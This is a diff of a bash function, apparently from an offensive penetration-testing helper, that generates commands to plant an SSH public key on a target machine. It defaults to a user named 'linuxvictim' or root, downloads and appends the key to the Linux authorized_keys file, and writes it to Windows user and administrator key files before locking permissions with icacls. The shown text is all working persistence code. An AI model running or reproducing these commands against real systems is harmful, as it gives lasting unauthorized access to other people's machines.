@@ -294,18 +294,22 @@ create_ssh_keys() {
         cat "$identity.pub" > authorized_keys
         chmod 600 authorized_keys    
     fi
-    if [[ -z $target_username ]]; then
-        target_username=linuxvictim
-    fi
-    local homedirectory
-    if [[ $target_username == "root" ]]; then
-        homedirectory="/root"
-    else
-        homedirectory="/home/$target_username"
+    if [[ -z $target_authorized_keys_location ]]; then
+
+        if [[ -z $target_username ]]; then
+            target_username=linuxvictim
+        fi
+        local homedirectory
+        if [[ $target_username == "root" ]]; then
+            homedirectory="/root"
+        else
+            homedirectory="/home/$target_username"
+        fi
+        target_authorized_keys_location="$homedirectory/.ssh/authorized_keys"
     fi
     echo "mkdir -p $homedirectory/.ssh"
-    generate_linux_download "authorized_keys" "$homedirectory/.ssh/authorized_keys"
-    echo "echo \"$(cat authorized_keys)\" >> $homedirectory/.ssh/authorized_keys"
+    generate_linux_download "authorized_keys" "$target_authorized_keys_location"
+    echo "echo \"$(cat authorized_keys)\" >> $target_authorized_keys_location"
     echo "echo $(cat authorized_keys) >> c:\\users\\$target_username\\.ssh\\authorized_keys"
     echo "echo $(cat authorized_keys) >> c:\\ProgramData\\ssh\\administrators_authorized_keys"
     echo 'icacls.exe "C:\ProgramData\ssh\administrators_authorized_keys" /inheritance:r /grant "Administrators:F" /grant "SYSTEM:F"'
